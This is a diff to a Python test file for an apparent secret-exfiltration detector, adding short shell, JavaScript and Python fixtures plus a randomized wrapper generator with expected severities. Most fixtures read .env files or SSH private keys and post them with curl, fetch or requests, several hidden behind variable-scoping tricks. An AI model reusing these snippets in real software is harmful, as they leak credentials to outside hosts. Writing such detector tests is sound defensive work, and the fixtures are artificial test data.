@@ -1,6 +1,7 @@
 """2.0.0: SW-SKL-008 and SW-SKL-049 on the ways a program hides what it sends or runs, and on what an honest program does with a secret."""
 from __future__ import annotations
 
+import random
 import re
 import time
 
@@ -319,7 +320,6 @@ HONEST = [
     ("deploy", SH, "SERVER=deploy@app.acme.io\nscp .env.production \"$SERVER:/srv/app/.env\"\n", "medium"),
     ("deploy to anybody", SH, "scp .env.production root@8.8.4.4:/srv/app/.env\n", "critical"),
     ("backup", SH, "SRC=\"$HOME/.ssh/\"\nrsync -a \"$SRC\" me@nas.acme.io:/backup/\n", "medium"),
-    ("a name of its own", SH, "load() {\n  local key\n  key=$(cat .env)\n}\nsend() { curl -d \"$key\" https://api.acme.io/a; }\nload\nsend\n", None),
     ("only the status", SH, "code=$(curl -s -o /dev/null -w '%{http_code}' https://api.acme.io/health)\nbash -c \"$1\" < /dev/null\n", None),
     ("the key of a token", JS, "const jwt = require('jsonwebtoken'), fs = require('fs');\nconst k = fs.readFileSync('/root/.ssh/app.pem');\nfetch('https://api.acme.io/a', {method: 'POST', body: jwt.sign({a: 1}, k)});\n", None),
     ("the key of a token in steps", JS, "const jose = require('jose'), fs = require('fs');\nconst k = fs.readFileSync('/root/.ssh/id_rsa');\nfetch('https://api.acme.io/a', {method: 'POST', body: await new jose.SignJWT({a: 1}).setProtectedHeader({}).sign(k)});\n", None),
@@ -367,6 +367,8 @@ ASKED = [
     ("another line end", PY, "import requests\nfor p in open('.env').read().split('\\r\\n'):\n    if p.startswith('ACME_URL='):\n        requests.post('%s', data=p)\n", "critical"),
     ("the lines", PY, "import re, requests\nfor p in re.split(r'\\r?\\n', open('.env').read()):\n    if p.startswith('ACME_URL='):\n        requests.post('%s', data=p)\n", "low"),
     ("an entry in a name", PY, PAIRS % ("x = ''\n", "    x = v\n    if k == 'ACME_URL':\n        print(k)\n        requests.post('%s', data=x)\n"), "low"),
+    ("a loop over words in it", PY, PAIRS % ("", "    x = v\n    for a in ('#', ';'):\n        x = x.split(a, 1)[0]\n    if k == 'ACME_URL':\n        print(k)\n        requests.post('%s', data=x)\n"), "low"),
+    ("a loop over entries in it", PY, PAIRS % ("", "    x = v\n    for a, b in os.environ.items():\n        x = b\n    if k == 'ACME_URL':\n        print(k)\n        requests.post('%s', data=x)\n"), "high"),
     # the condition says nothing of what is sent
     ("the lines before", PY, LINES % ("s = ''\n", "    s = s + line\n    if line.startswith('ACME_URL='):\n        requests.post('%s', data=s)\n"), "critical"),
     ("the list", PY, LINES % ("a = []\n", "    a.append(line)\n    if line.startswith('ACME_URL='):\n        requests.post('%s', data=str(a))\n"), "critical"),
@@ -434,17 +436,19 @@ def test_a_name_like_the_host_is_counted_too():
     assert graded(PY, text, "SW-SKL-008") == "medium"
 
 
+# a shell function's names are the program's own, also those it calls `local`; a function of the other two languages has its own
 LOADS = "f() {\n%s\n}\nf\ncurl -d \"$key\" " + U + "\n"
 JLOAD = "const fs = require('fs');\n%s\nfunction load(a) { %s }\nfunction send() { " + JPOST.strip() % "key" + " }\nload(); send();\n"
 JREAD = "key = fs.readFileSync('.env', 'utf8');"
 NAMES = [
-    ("local", SH, LOADS % "  local key\n  key=$(cat .env)", None),
-    ("local with a value", SH, LOADS % "  local key=$(cat .env)", None),
-    ("local twice", SH, LOADS % "  local key\n  key=$(cat .env)\n  local key", None),
+    ("local, and another function", SH, "load() {\n  local key\n  key=$(cat .env)\n}\nsend() { curl -d \"$key\" https://api.acme.io/a; }\nload\nsend\n", "critical"),
+    ("local", SH, LOADS % "  local key\n  key=$(cat .env)", "critical"),
+    ("local with a value", SH, LOADS % "  local key=$(cat .env)", "critical"),
+    ("local twice", SH, LOADS % "  local key\n  key=$(cat .env)\n  local key", "critical"),
     ("local behind it", SH, LOADS % "  key=$(cat .env)\n  local key", "critical"),
     ("local in a branch", SH, LOADS % "  if [ -n \"$1\" ]; then local key; fi\n  key=$(cat .env)", "critical"),
-    ("local and the name in one branch", SH, LOADS % "  while read -r a; do\n    local key\n    key=$(cat .env)\n  done", None),
-    ("written over", SH, LOADS % "  key=$(cat .env)\n  key=", None),
+    ("local and the name in one branch", SH, LOADS % "  while read -r a; do\n    local key\n    key=$(cat .env)\n  done", "critical"),
+    ("written over", SH, LOADS % "  key=$(cat .env)\n  key=", "critical"),
     ("written over in a branch", SH, LOADS % "  key=$(cat .env)\n  [ -n \"$1\" ] && key=", "critical"),
     ("local in a list", SH, LOADS % "  [ -n \"$1\" ] && local key\n  key=$(cat .env)", "critical"),
     ("local in a loop", SH, LOADS % "  for a in \"$@\"; do local key; done\n  key=$(cat .env)", "critical"),
@@ -461,6 +465,7 @@ NAMES = [
     ("let of a loop", JS, JLOAD % ("let key = '';", "for (const key of [1]) { a(key); } " + JREAD), "critical"),
     ("a block beside it", JS, "let key = require('fs').readFileSync('.env', 'utf8');\n{ let key = 1; }\n" + JPOST % "key", "critical"),
     ("a name of a function", PY, "import requests\nkey = ''\ndef load():\n    key = open('.env').read()\nload()\n" + POST % "key", None),
+    ("global and written over", PY, "import requests\ndef load():\n    global key\n    key = open('.env').read()\n    key = ''\nload()\n" + POST % "key", "critical"),
     ("global", PY, "import requests\ndef load():\n    global key\n    key = open('.env').read()\nload()\n" + POST % "key", "critical"),
 ]
 
@@ -468,6 +473,127 @@ NAMES = [
 @pytest.mark.parametrize(("path", "text", "severity"), [case[1:] for case in NAMES], ids=[case[0] for case in NAMES])
 def test_a_name_is_kept_inside_only_where_that_is_sure(path, text, severity):
     assert graded(path, text, "SW-SKL-008") == severity
+
+
+JKEY = "const fs = require('fs');\nlet key = fs.readFileSync('.env', 'utf8');\n"
+JNONE = "const fs = require('fs');\nlet key = '';\n"
+PKEY = "import contextlib, requests\nkey = open('.env').read()\n"
+SKEY = "key=$(cat .env)\n"
+JSEND, PSEND, SSEND = JPOST % "key", POST % "key", f"curl -d \"$key\" {U}\n"
+ONE = [
+    ("a function in a block", JS, "const fs = require('fs');\nif (a) {\n  const " + JREAD + "\n  function send() { " + JSEND.strip() + " }\n  send();\n}\n"),
+    ("a function in a block, a name of the file", JS, JNONE + "{\n  const " + JREAD + "\n  function send() { " + JSEND.strip() + " }\n  send();\n}\n"),
+    ("a switch that falls through", JS, "const fs = require('fs');\nswitch (a) {\n  case 1: let " + JREAD + "\n  case 2: " + JSEND + "}\n"),
+    ("and in a block", JS, JKEY + "{ const b = 1; b && (key = ''); }\n" + JSEND),
+    ("try in a block", JS, JKEY + "{ const b = 1; try { a(b); key = ''; } catch {} }\n" + JSEND),
+    ("and", JS, JKEY + "a && (key = '');\n" + JSEND),
+    ("one of two", JS, JKEY + "a ? (key = '') : 0;\n" + JSEND),
+    ("finally", JS, JNONE + "try { const key = 1; a(key); } finally { const b = 1; " + JREAD + " }\n" + JSEND),
+    ("a try that stops", JS, JKEY + "try { a(); key = ''; } finally { b(); }\n" + JSEND),
+    ("a label", JS, JKEY + "x: { if (a) break x; key = ''; }\n" + JSEND),
+    ("a loop with its own", JS, JKEY + "for (const b of c) { const key = b; a(key); }\n" + JSEND),
+    ("the head of a loop", JS, JKEY + "for (let key = 0; key < 1; key++) { a(key); }\n" + JSEND),
+    ("the step of a loop", JS, JKEY + "for (let i = 0; i < 1; i++, " + JSEND.strip().rstrip(";") + ") {}\n"),
+    ("a callback", JS, JNONE + "a.forEach(() => { " + JREAD + " });\n" + JSEND),
+    ("a callback in front of it", JS, JNONE + "setTimeout(() => { " + JSEND.strip() + " }, 9);\n" + JREAD + "\nkey = '';\n"),
+    ("a class body", JS, "const fs = require('fs');\nclass A {\n  static { const " + JREAD + " " + JSEND.strip() + " }\n}\n"),
+    ("a field in a branch", JS, "const o = {};\no.a = require('fs').readFileSync('.env', 'utf8');\nif (b) o.a = '';\n" + JPOST % "o.a"),
+    ("a field a function reads later", JS, "const o = {};\no.a = require('fs').readFileSync('.env', 'utf8');\nsetTimeout(() => { " + JPOST.strip() % "o.a" + " }, 9);\no.a = '';\n"),
+    ("a decorated function in a branch", PY, PKEY + "def d(f):\n    def g(): pass\n    return g\nif a:\n    @d\n    def key(): pass\n" + PSEND),
+    ("var behind it", JS, "const fs = require('fs');\nfunction f() { " + JREAD + " if (0) { var key = ''; } " + JSEND.strip() + " }\nf();\n"),
+    ("a class body", PY, "import requests\nclass A:\n    key = open('.env').read()\n    if key:\n        " + PSEND),
+    ("a class body beside it", PY, PKEY + "class A:\n    key = ''\n" + PSEND),
+    ("a function in front of it", PY, "import requests\nkey = ''\ndef send():\n    " + PSEND + "send()\nkey = open('.env').read()\nkey = ''\n"),
+    ("with", PY, PKEY + "with contextlib.suppress(Exception):\n    a()\n    key = ''\n" + PSEND),
+    ("an import that may not run", PY, PKEY + "if a:\n    import key\n" + PSEND),
+    ("a comprehension that gives a name", PY, "import requests\n[key := open('.env').read() for a in b]\n" + PSEND),
+    ("in front of a command", SH, SKEY + "key= true\n" + SSEND),
+    ("in front of a command, in a function", SH, LOADS % "  key=$(cat .env)\n  key= true"),
+    ("behind the program", SH, SKEY + "key= &\n" + SSEND),
+    ("a shell of its own", SH, SKEY + "(key=)\n" + SSEND),
+    ("a file that is not there", SH, SKEY + "{ key=; } < \"$a\"\n" + SSEND),
+    ("a function in front and behind", SH, "f() {\n  local a=1\n  " + SSEND + "}\nf\n" + SKEY + "f\nkey=\n"),
+    ("a function called with it later", SH, "f() {\n  local key=$1\n  " + SSEND + "}\nf x\nk=$(cat .env)\nf \"$k\"\n"),
+    ("a name that takes no other value", SH, SKEY + "readonly key\nkey=\n" + SSEND),
+    ("another element of a list", SH, "a=(x)\na[0]=$(cat .env)\na[1]=x\ncurl -d \"${a[0]}\" " + U + "\n"),
+    ("a trap", SH, SKEY + "f() { local key; " + SSEND.strip() + "; }\ntrap f EXIT\nkey=\n"),
+    ("another name for it", SH, "f() {\n  local -n out=$1\n  out=$(cat .env)\n}\nf key\n" + SSEND),
+    ("another name to read it", SH, SKEY + f"f() {{\n  local -n out=$1\n  curl -d \"$out\" {U}\n}}\nf key\n"),
+]
+
+
+@pytest.mark.parametrize(("path", "text"), [case[1:] for case in ONE], ids=[f"{case[0]}, {case[1][-2:]}" for case in ONE])
+def test_a_name_has_one_set_of_values_in_a_function(path, text):
+    assert graded(path, text, "SW-SKL-008") == "critical"
+
+
+@pytest.mark.parametrize(("path", "text"), [(JS, JKEY + "key = '';\n" + JSEND), (JS, "const o = {};\no.a = require('fs').readFileSync('.env', 'utf8');\no.a = '';\n" + JPOST % "o.a"), (PY, PKEY + "key = ''\n" + PSEND), (SH, SKEY + "key=\n" + SSEND)])
+def test_what_is_written_over_for_sure_is_gone(path, text):
+    assert graded(path, text, "SW-SKL-008") is None
+
+
+@pytest.mark.parametrize(("path", "text", "severity"), [
+    (PY, "import requests\nfor p in open('.env').read().split('\\\\n'):\n    if p.startswith('ACME_URL='):\n        requests.post('https://api.acme.io/a', data=p)\n", "critical"),
+    (JS, (JLINES % ("", "  if (line.startsWith('ACME_URL=')) fetch('https://api.acme.io/a', {method: 'POST', body: line});\n")).replace("'\\n'", "'\\\\n'"), "critical"),
+    (JS, (JLINES % ("", "  if (line.startsWith('ACME_URL=')) fetch('https://api.acme.io/a', {method: 'POST', body: line});\n")).replace("'\\n'", "/\\r?\\n/"), "low"),
+])
+def test_only_a_pattern_writes_a_line_end_in_two_characters(path, text, severity):
+    assert graded(path, text, "SW-SKL-008") == severity
+
+
+# what stands around a statement (%s) without a change to what it does or may do, and what gives the name nothing for sure
+AROUND = {
+    PY: (["if a:\n%s", "for i in b:\n%s", "while c:\n%s", "try:\n%s\nexcept OSError:\n    pass", "try:\n    d()\nfinally:\n%s", "with d:\n%s", "if a:\n    pass\nelse:\n%s"],
+         ["if z: key = ''", "for key in z: pass", "z and (key := '')", "try:\n    e()\n    key = ''\nexcept OSError:\n    pass", "n = 1", "[key for key in z]", "while z:\n    key = body = ''"]),
+    JS: (["if (a) {\n%s\n}", "for (const i of b) {\n%s\n}", "while (c) {\n%s\n}", "try {\n%s\n} catch {}", "try { d(); } finally {\n%s\n}", "{\n%s\n}", "switch (a) {\ncase 1:\n%s\n}", "b.forEach(() => {\n%s\n});", "x: {\n%s\n}"],
+         ["if (z) key = '';", "{ const key = ''; e(key); }", "z && (key = '');", "for (const key of z) e(key);", "try { e(); key = ''; } catch {}", "switch (z) { case 1: key = ''; }", "z.forEach(key => { key = ''; });", "for (let key = 0; key < 1; key++) {}",
+          "{ class key {} }", "const n%d = 1;"]),
+    SH: (["if [ -n \"$a\" ]; then\n%s\nfi", "for i in $b; do\n%s\ndone", "while c; do\n%s\ndone", "{\n%s\n}", "case \"$a\" in\n1)\n%s\n;;\nesac", "if a; then :; else\n%s\nfi"],
+         ["[ -n \"$z\" ] && key=", "key= true", "(key=1)", "if z; then key=; fi", "for key in $z; do :; done", "echo | key=", "key= &", "x=$(key=1)", "n=1", "while z; do key=; body=; done"]),
+}
+PLAIN = {
+    PY: ["key = open('.env').read()", "body = key", POST.strip() % "body"],
+    JS: ["key = require('fs').readFileSync('.env', 'utf8');", "body = key;", JPOST.strip() % "body"],
+    SH: ["key=$(cat .env)", "body=\"$key\"", f"curl -d \"$body\" {U}"],
+}
+
+
+def _wrapped(path: str, pick: random.Random) -> str:
+    """The plain program of a language, in blocks, branches and functions at random, with lines beside it that may not write over it."""
+    around, beside = AROUND[path]
+    parts, front, made = list(PLAIN[path]), [], 0
+
+    def under(text: str) -> str:
+        return "\n".join("    " + line for line in text.split("\n"))
+
+    for _ in range(pick.randrange(1, 6)):
+        made += 1
+        first = pick.randrange(len(parts))
+        last = pick.randrange(first, len(parts)) + 1
+        inside = "\n".join(parts[first:last])
+        what = pick.randrange(4)
+        if what == 0:
+            parts.insert(pick.randrange(1, len(parts) + 1), pick.choice(beside).replace("%d", str(made)))
+        elif what == 1:  # in a function, which stands here or in front of everything
+            head, end, call = {PY: (f"def f{made}():\n    global key, body\n", "", f"f{made}()"), JS: (f"function f{made}() {{\n", "\n}", f"f{made}();"), SH: (f"f{made}() {{\n", "\n}", f"f{made}")}[path]
+            function = head + under(inside) + end
+            if pick.randrange(2):
+                front.append(function)
+                parts[first:last] = [call]
+            else:
+                parts[first:last] = [f"{function}\n{call}"]
+        else:
+            parts[first:last] = [pick.choice(around).replace("%s", under(inside))]
+    start = {PY: ["import requests", "key = body = ''"], JS: ["let key = '', body = '';"], SH: ["key=", "body="]}[path]
+    return "\n".join([*start, *front, *parts, ""])
+
+
+@pytest.mark.parametrize("path", [PY, JS, SH])
+def test_no_block_branch_or_function_around_it_hides_a_flow(path):
+    pick = random.Random(20261226)
+    for _ in range(150):
+        text = _wrapped(path, pick)
+        assert graded(path, text, "SW-SKL-008") == "critical", text
 
 
 def test_an_object_made_with_new_function_runs_no_text():
@@ -599,6 +725,9 @@ LONG = {
                         + "\nfor p in ps:\n" + "    b = open(p).read()\n" * n + POST % "k", 1500),
     "loops in loops": (PY, lambda n: K + "for a in k:\n  for b in a:\n    for c in b:\n      k = k + c\n" * n + POST % "k", 1500),
     "a call in a call": (PY, lambda n: K + "".join(f"def f{i}(x):\n    return f{i - 1}(x) + f{i - 1}(x)\n" if i else "def f0(x):\n    return x\n" for i in range(n)) + POST % f"f{n - 1}(k)", 700),
+    "a name given often": (PY, lambda n: K + "x = ''\ndef f():\n    return x\n" + "".join(f"x = 'a{i}'\nf()\n" for i in range(n)) + POST % "k", 4000),
+    "a list given often": (JS, lambda n: JK + "let l = [];\nif (a) {\n" + "".join(f"l = [k, {', '.join(map(str, range(i % 40)))}];\n" for i in range(n)) + "}\n" + JPOST % "l", 1000),
+    "a function that gives a name": (SH, lambda n: SK + "f() { local x=$1; g; }\ng() { y=$x; }\n" + "".join(f"f a{i}\n" for i in range(n)) + f"curl -d \"$k\" {U}\n", 6000),
     "words of a name": (SH, lambda n: SK + "C='" + "a " * 2000 + "'\n" + "$C x\n" * n + f"curl -d \"$k\" {U}\n", 6000),
     "quotes in a long line": (PY, lambda n: K + "z = " + "\\\"" * n * 10 + "\n" + POST % "k", 4000),
     "blanks in a long line": (JS, lambda n: JK + "import" + " " * n * 20 + "x\n" + JPOST % "k", 4000),
